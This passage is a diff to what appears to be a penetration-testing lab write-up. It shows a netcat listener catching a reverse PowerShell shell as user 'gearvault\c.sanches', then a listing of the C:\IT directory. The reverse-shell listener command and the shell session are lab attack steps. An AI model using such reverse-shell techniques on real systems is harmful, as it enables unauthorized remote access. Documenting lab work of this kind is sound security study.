@@ -798,8 +798,41 @@ evil-winrm-py PS C:\ProgramData>
 Now using the built in shell feature ill get a shell
 
 ```python
+❯❯❯ rlwrap nc -lnvp 1339
+listening on [any] 1339 ...
+connect to [192.168.211.2] from (UNKNOWN) [10.0.0.4] 50080
+Windows PowerShell
+Copyright (C) Microsoft Corporation. All rights reserved.
 
+PS C:\Windows\system32> whoami
+whoami
+gearvault\c.sanches
+PS C:\Windows\system32> 
 ```
+
+I now have a shell as this user
+
+```python
+PS C:\IT> dir
+dir
+
+
+    Directory: C:\IT
+
+
+Mode                 LastWriteTime         Length Name                                                                 
+----                 -------------         ------ ----                                                                 
+d-----        10/18/2026   9:02 AM                Logs                                                                 
+d-----         10/9/2026   4:22 PM                Scripts                                                              
+d-----        10/17/2026   1:20 PM                Tools                                                                
+
+
+PS C:\IT> 
+```
+
+And now as this user i can access this IT dir
+
+
 
 
 
